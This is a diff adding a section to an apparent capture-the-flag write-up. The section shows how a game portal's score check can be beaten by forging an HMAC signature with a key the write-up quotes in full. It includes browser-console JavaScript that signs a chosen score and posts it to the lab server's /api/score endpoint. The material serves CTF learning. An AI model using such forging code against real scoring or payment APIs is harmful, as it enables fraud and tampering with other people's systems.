@@ -33,6 +33,27 @@ Nmap done: 1 IP address (1 host up) scanned in 19.08 seconds
 <img width="998" height="331" alt="image" src="https://github.com/user-attachments/assets/02f3b19a-7296-4e47-9438-4455a37f5f95" />
 
 
+
+### Flag 1 — "Claim the prize the game always promised"
+
+We need the score the server considers a win. "round numbers" hints the win threshold is a round number. Typically these boxes want an exact value or ≥ some threshold. The HMAC is `HMAC-SHA256(key="yeti-loves-round-numbers", msg=String(score))` hex.
+
+You can do this two ways:
+
+**A. Browser console (easiest)** — on the portal page, paste:
+
+
+```js
+const s = 1337; // try a round number
+const sig = hmacSha256Hex("yeti-loves-round-numbers", String(s));
+fetch("/api/score", {
+  method:"POST",
+  headers:{"Content-Type":"application/json"},
+  body: JSON.stringify({score:s, sig})
+}).then(r=>r.json()).then(console.log);
+```
+
+
 ```
 http://10.114.168.49:31337/vault
 ```
